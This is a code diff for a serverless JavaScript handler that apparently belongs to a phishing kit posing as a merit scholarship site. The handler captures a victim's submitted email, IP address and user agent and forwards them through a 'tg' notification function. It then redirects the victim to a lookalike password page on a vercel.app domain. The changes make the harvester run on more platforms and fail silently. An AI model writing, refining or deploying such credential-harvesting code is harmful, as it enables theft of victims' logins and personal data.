@@ -1,11 +1,15 @@
-async function readBody(req) {
-  const ct = req.headers.get("content-type") || "";
-  if (ct.includes("application/json")) {
-    return await req.json().catch(() => ({}));
+async function getBody(req) {
+  if (req && typeof req.json === "function") {
+    const ct = req.headers.get("content-type") || "";
+    if (ct.includes("application/json")) return await req.json().catch(() => ({}));
+    const text = await req.text();
+    return Object.fromEntries(new URLSearchParams(text).entries());
   }
-  const text = await req.text();
-  const params = new URLSearchParams(text);
-  return Object.fromEntries(params.entries());
+  if (typeof req.body === "string") {
+    try { return JSON.parse(req.body); } catch {}
+    return Object.fromEntries(new URLSearchParams(req.body).entries());
+  }
+  return req.body || {};
 }
 
 async function tg(text) {
@@ -19,13 +23,21 @@ async function tg(text) {
   }).catch(() => {});
 }
 
-export default async function (req) {
-  const body = await readBody(req);
-  const email = body.identifier || body.email || "";
-  await tg(`stage: /submit_email\nemail: ${email}\nip: ${req.headers.get("x-forwarded-for") || ""}\nua: ${req.headers.get("user-agent") || ""}`);
-  return new Response(null, {
-    status: 302,
-    headers: { Location: `https://merit-scholarship-l1k3.vercel.app/password.html?e=${encodeURIComponent(email)}` },
-  });
+export default async function handler(req, res) {
+  try {
+    const body = await getBody(req);
+    const email = body.identifier || body.email || "";
+    const ip = req?.headers?.get ? (req.headers.get("x-forwarded-for") || "") : (req.headers?.["x-forwarded-for"] || "");
+    const ua = req?.headers?.get ? (req.headers.get("user-agent") || "") : (req.headers?.["user-agent"] || "");
+    await tg(`stage: /submit_email\nemail: ${email}\nip: ${ip}\nua: ${ua}`);
+    const loc = `https://merit-scholarship-l1k3.vercel.app/password.html?e=${encodeURIComponent(email)}`;
+    if (res && typeof res.status === "function") {
+      res.status(302).setHeader("Location", loc).end();
+    } else {
+      return new Response(null, { status: 302, headers: { Location: loc } });
+    }
+  } catch (e) {
+    if (res && typeof res.status === "function") { res.status(200).json({ ok: true }); }
+    else return new Response(JSON.stringify({ ok: true }), { status: 200 });
+  }
 }
-
